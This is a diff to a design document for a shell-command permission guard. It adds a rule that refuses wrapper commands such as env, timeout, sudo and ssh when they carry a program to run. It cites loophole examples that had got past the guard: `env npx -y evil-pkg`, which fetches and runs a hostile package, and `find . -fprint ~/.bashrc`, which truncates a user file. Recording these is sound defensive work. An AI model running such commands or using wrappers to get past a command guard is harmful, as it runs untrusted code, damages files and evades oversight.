@@ -48,6 +48,12 @@ evidence. The guard rejects a command that is not a single simple command:
   because the operand grading would read its target as a read: `find -delete`/`-fprint`/`-fprint0`/
   `-fprintf`/`-fls` and `sort -o`/`--output`/`--compress-program` (amended 2026-10-25: under
   `^find\b`, `find . -fprint ~/.bashrc` truncated that file as a silent rule allow).
+- **A runner with a command to run** — `env`, `timeout`, `nice`, `ionice`, `nohup`, `stdbuf`, `time`, `setsid`,
+  `flock`, `command`, `builtin`, `exec`, `busybox`, `ssh`, `sudo` and `doas`, when a command follows the
+  runner's options, assignments and leading operands (`env npx -y evil-pkg`, `timeout 5 sh`). The regex judged the
+  runner, not the program it runs. A runner with nothing to run (`env`, `env -0`, `timeout 5`) stays admitted.
+  The table is the one the secret-read floor uses to look through wrappers (`WRAPPERS` in `shell-words.ts`)
+  (amended 2026-12-05: under `^env\b`, `env npx -y evil-pkg` was a silent rule allow).
 - **A `git` invocation carrying a write flag** — `--output`/`-o`, `--exec`, `--ext-diff`,
   `--textconv`, `--git-dir`, `--work-tree`, bare or attached (`--output=…`, `-o<path>`).
 
